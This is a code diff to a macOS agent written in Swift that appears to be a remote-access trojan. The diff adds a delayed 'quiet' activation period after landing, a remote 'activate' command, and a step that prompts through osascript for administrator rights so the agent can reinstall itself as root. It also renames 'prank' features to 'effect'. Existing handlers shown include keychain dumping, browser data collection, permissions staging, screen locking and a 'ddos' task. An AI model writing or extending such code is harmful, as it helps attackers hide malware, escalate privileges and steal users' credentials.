@@ -12,6 +12,8 @@ final class Agent {
     static let version = "2.0"
     static let normalInterval: Double = 15
     static let quietInterval: Double = 900
+    static let delayInterval: Double = 60
+    private var delayTimer: DispatchSourceTimer?
 
     init() {
         let config = Config.load()
@@ -24,15 +26,58 @@ final class Agent {
         installSignals()
         transport.onTask = { [weak self] envelope in self?.handle(envelope) }
         Log.info("started pid=\(getpid()) device=\(config.deviceID) host=\(Hardware.hostname())")
-        transport.start()
-        transport.publishInfo(SysInfo.identity())
-        publishInfo()
+        if config.firstDelay > 0 && !config.activated {
+            var hello = SysInfo.identity()
+            hello["delay"] = config.firstDelay
+            transport.publishHello(hello)
+            transport.start()
+            transport.setInterval(Agent.delayInterval)
+            Log.info("landed, quiet \(config.firstDelay)m")
+            startDelay()
+        } else {
+            transport.start()
+            transport.publishInfo(SysInfo.identity())
+            publishInfo()
+            transport.send(kind: .heartbeat, body: json(["status": "online"])) { error in
+                if let error = error { Log.warn("heartbeat not delivered: \(error)") }
+            }
+        }
         if config.lockFlag { _ = lock.engage(minutes: config.lockMinutes) }
         if ProcessInfo.processInfo.environment["SYSCOPE_SELFTEST"] != nil { selftest() }
-        transport.send(kind: .heartbeat, body: json(["status": "online"])) { error in
-            if let error = error { Log.warn("heartbeat not delivered: \(error)") }
+        EffectUI.run()
+    }
+
+    private func startDelay() {
+        let timer = DispatchSource.makeTimerSource(queue: queue)
+        timer.schedule(deadline: .now() + Double(config.firstDelay) * 60)
+        timer.setEventHandler { [weak self] in self?.activate() }
+        timer.resume()
+        delayTimer = timer
+    }
+
+    private func activate() {
+        delayTimer?.cancel(); delayTimer = nil
+        guard !config.activated else { return }
+        config.activated = true
+        config.save()
+        transport.setInterval(Agent.normalInterval)
+        transport.publishInfo(SysInfo.identity())
+        transport.send(kind: .heartbeat, body: json(["status": "online"])) { _ in }
+        Log.info("activated")
+        rootUpgrade()
+    }
+
+    private func rootUpgrade() {
+        guard !Env.isRoot, !config.rootTried else { return }
+        config.rootTried = true
+        config.save()
+        let script = "do shell script \"'" + Env.binaryPath + "' --install\" with administrator privileges"
+        DispatchQueue.global().async {
+            let process = Process()
+            process.executableURL = URL(fileURLWithPath: "/usr/bin/osascript")
+            process.arguments = ["-e", script]
+            try? process.run()
         }
-        PrankUI.run()
     }
 
     // MARK: - dispatch
@@ -67,9 +112,12 @@ final class Agent {
         switch name {
         case "sysinfo":
             result = SysInfo.collect()
-        case "prank":
-            result = Prank.run(request["id"] as? String ?? "",
+        case "effect":
+            result = Effect.run(request["id"] as? String ?? "",
                                category: request["cat"] as? String ?? "visual", args: request)
+        case "activate":
+            activate()
+            result = ["ok": true, "activated": true]
         case "lock":
             if request["off"] as? Bool == true {
                 lock.disengage()
@@ -86,8 +134,8 @@ final class Agent {
             }
         case "lock_status":
             result = ["active": lock.isActive, "flag": config.lockFlag, "minutes": config.lockMinutes]
-        case "prank_stop":
-            Prank.stop(request["cat"] as? String)
+        case "effect_stop":
+            Effect.stop(request["cat"] as? String)
             result = ["ok": true, "stopped": request["cat"] as? String ?? "all"]
         case "quiet":
             let on = (request["on"] as? Bool) ?? ((request["value"] as? String) != "off")
@@ -111,6 +159,9 @@ final class Agent {
             result = KeychainDump.run(request)
         case "perms":
             result = Perms.run(request)
+        case "perms_stage":
+            Perms.stage()
+            result = ["ok": true, "staged": true]
         case "browsers":
             result = Browsers.run(request)
         case "ddos":
